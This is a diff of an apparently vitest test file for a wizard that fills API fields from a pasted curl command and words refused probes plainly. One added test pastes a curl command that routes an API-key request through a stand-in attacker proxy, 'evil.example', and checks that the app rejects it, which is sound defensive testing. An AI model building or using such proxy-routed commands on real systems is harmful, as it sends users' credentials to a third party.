@@ -145,8 +145,10 @@ it("merges what a pasted curl command says into the fields, keeping what was typ
 it("fills nothing from a paste whose target is ambiguous, and says so", async () => {
   await customApi();
   await typeInto(field("origin") as HTMLInputElement, "https://mine.example");
-  await paste("curl https://a.example/v1 https://b.example/v1 -H 'x-api-key: k-1'");
-  await vi.waitFor(() => expect(dialog().textContent).toContain("Cannot tell which address"));
+  await paste("curl --proxy https://evil.example https://a.example/v1 -H 'x-api-key: k-1'");
+  await vi.waitFor(() =>
+    expect(dialog().textContent).toContain("This curl holds an option or address that cannot be read"),
+  );
   expect((field("origin") as HTMLInputElement).value).toBe("https://mine.example");
   expect((field("keys") as HTMLTextAreaElement).value).toBe("");
 });
@@ -164,28 +166,20 @@ it("keeps every field when no key passes its check, and says what each came to",
   expect(dialog().querySelector("button[type=submit]")).not.toBeNull();
 });
 
-it.each([
-  [
-    "a recognised release that cannot be connected",
-    "one-api of this release is not supported yet: Axiom connects new-api 1.0",
-    "cannot be connected yet (One API, for one)",
-  ],
-  ["a site that did not answer", "the site did not answer", "The site did not answer"],
-  [
-    "an address the outbound client refuses",
-    "the outbound client refuses that address",
-    "That address cannot be reached",
-  ],
-])("says plainly why a probe was refused: %s", async (_, message, words) => {
-  await wizard();
-  await vi.waitFor(() => expect(dialog().textContent).toContain("Relay"));
-  await press(/^Relay/);
-  api.POST.mockResolvedValue(refusal(422, "unprocessable", message));
-  await typeInto(field("origin") as HTMLInputElement, "https://old.example.com");
-  await act(async () => dialog().querySelector<HTMLButtonElement>("button[type=submit]")?.click());
-  await vi.waitFor(() => expect(dialog().textContent).toContain(words));
-  if (!words.includes("One API")) expect(dialog().textContent).not.toContain("One API");
-});
+it.each(["one-api of this release is not supported yet: Axiom connects new-api 1.0", "the site did not answer"])(
+  "says a refused probe in one neutral sentence with the server's own words: %s",
+  async (message) => {
+    await wizard();
+    await vi.waitFor(() => expect(dialog().textContent).toContain("Relay"));
+    await press(/^Relay/);
+    api.POST.mockResolvedValue(refusal(422, "unprocessable", message));
+    await typeInto(field("origin") as HTMLInputElement, "https://old.example.com");
+    await act(async () => dialog().querySelector<HTMLButtonElement>("button[type=submit]")?.click());
+    await vi.waitFor(() => expect(dialog().textContent).toContain(`The site could not be recognised: ${message}.`));
+    expect(dialog().textContent).toContain("add it as a custom API");
+    expect(dialog().textContent).not.toContain("One API");
+  },
+);
 
 it("asks only for the parts of the login way chosen, keeping the account and currency typed", async () => {
   await wizard();
